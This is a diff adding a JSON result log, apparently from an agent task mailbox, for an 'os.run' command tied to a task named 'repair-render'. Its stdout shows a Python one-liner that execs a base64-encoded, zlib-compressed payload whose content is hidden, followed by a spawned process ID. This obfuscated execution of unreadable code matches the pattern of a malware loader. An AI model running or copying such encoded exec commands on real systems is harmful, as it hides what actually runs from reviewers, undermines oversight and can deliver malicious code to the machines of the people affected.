@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-ig-dgx-repair-render-001",
+  "replyTo": "task-20261202-ig-dgx-repair-render-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-02T10:41:21.467534+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eJyFVV2O2zYQfvcphAUMSjUt68f22lrwwU3QNG0CLLJGW0ArLMYS5WVLUSpJr729QG7RM+QO2YN1KHvjtEnQF3KGGn7z8ZshVeu28Tqw91JsPNF0rbbeNbqDk212m063JTdm4JZ98iKb/CTUzoxvQFWb9jAR23G1PYytsJKH9mBJEO61sPzO8oP1L16tV94vr8nL1a1avVt9fO99fL9683blrVc/r58+PP399OGCclW2lVBbRna2Hi9IMKhZfpFH2UNhSpCcxdEiyuJlEtFKwx6zsgOLskeWRlG2P369Z9MkyspWtpptJJR/ZJbVQsqMK9ggBJHWt3QZJos0TQPSAzmGrG6VxUCMeHF7m01+Fapq92byAy6bCWgBclOF1tYkc+GfRf6PDJkDPvLZ36MevW/EX5xdzjMpFL8zHZTu1Mj7wPz92OHf7YNJgidzh/k68/yhuCgGdas9o0vagbbGE8rL/ZjmfkSnYUyjgPpuvgyXdB7OZ+g6M47C2cyNMS7EMY3T3ndjUOBS0gOk4YLGc3SdMQ8TGi/DBbrOXITLGU2SHqC3cfN0QZNLXCmCIht4ChpuWE7M0MDQkKHvSIrAc3yF46lBbbkvufJ76kFQXNUhdB1XlU/yYZVBAaaTwrJh9QngHE4JCX9vhcJYMjqMSEF66IOD7nMHQTA4ZqM+0A21gfvE1a7hGiw/wWTe50lNAVaLhhmLH9nQoPIVThQMt5017Hp9M75Zr96t0aBQcQmPzDGVksU5DKOkKpBonz4XBXVpdbtDbPtdHEVYDTwDWiOB3J4LZ49FS2mahJeuXnQ67XWe0ek8TFFM7wtdvpXZ4X0tIaaTsOHSsLNqz5vEuSR5HFHXDljqlOIdS2KsMU2QGrZTRGdREZxrdAQcEWjEgQnV7VCfOM5UqxuQrrujrNqh0qJVTLZYa2MpdFDlUOC9BmyNum46viWUjB/dIHD49Ki85ZWAiVBYia2G5u7l9rc/38Dj9+bHOGy6KTk2vupZk2q3Gce4280Jzpp3IPS4dkqc3RZpn71StoYTFBdGSOXfyf9zlclIjQhmTTHrMRovv+X6rmybTvIDbr06yVpjX44b6HAJryc5O9A7FofZLFzES+eV2QNO+N4ekvnULXSaY6OhtZNWQw3G9mG6xul5C+AEUPbQ7UMtYWvQHrngvmu/FBE0vh/j01mOp+cVnp+DOkkp2y1z6nz7UT+JhkgV1yHGY5o9Ca46dv4vhNc9BlBjq3ZnsehbZ3Kte7PUvG+GnjJb4F4tlPXJ9euXhHZhJ6pg8A/Olge2')).decode())\nPID 8596\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-141121.log",
+    "duration_ms": 1799,
+    "success": true
+  }
+}
